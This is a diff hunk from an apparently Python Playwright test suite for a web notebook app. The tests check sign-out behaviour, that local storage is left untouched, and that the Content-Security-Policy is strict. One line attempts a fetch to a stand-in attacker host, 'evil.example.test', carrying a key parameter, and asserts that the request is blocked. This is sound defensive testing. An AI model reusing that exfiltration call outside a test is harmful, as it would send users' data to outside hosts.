@@ -67,7 +67,7 @@ with sync_playwright() as p:
     ok(x.evaluate("async()=>{try{await fetch('https://evil.example.test/?k=1',{mode:'no-cors'});return 'sent'}catch(_){return 'stopped'}}") == "stopped" and not any("evil" in u for u in x.asked if u.startswith("https://evil")), "nor can anything be sent to another address")
     touched = set(x.evaluate("window.touched")); left = x.evaluate("ks=>ks.map(k=>localStorage[k])", list(KEYS))
     ok(touched <= {"daftar-space-session", "daftar-space-last"} and left == list(KEYS.values()), f"the notebook's and the beta's storage is neither read nor changed {sorted(touched)}")
-    btn(x, "اخرج من الحساب").click(); x.wait_for_selector("[name=email]"); ok(x.evaluate("ks=>ks.map(k=>localStorage[k])", list(KEYS)) == list(KEYS.values()), "signing out leaves them too"); x.context.close()
+    btn(x, "اخرج من الحساب").click(); x.wait_for_selector("#f-login"); ok(x.evaluate("ks=>ks.map(k=>localStorage[k])", list(KEYS)) == list(KEYS.values()), "signing out leaves them too"); x.context.close()
     csp = dict(d.strip().split(" ", 1) for d in re.search(r'Content-Security-Policy" content="([^"]+)"', HTML)[1].split(";"))
     ok(csp == {"default-src": "'none'", "script-src": csp["script-src"], "style-src": csp["style-src"], "font-src": "data:", "img-src": "data:", "connect-src": "https://example-project.supabase.co", "base-uri": "'none'", "form-action": "'none'"}, "the policy has these rules and no other")
     ok(all(re.fullmatch(r"'sha256-[A-Za-z0-9+/]{43}='", csp[k]) for k in ("script-src", "style-src")), "one script and one style, by hash only")
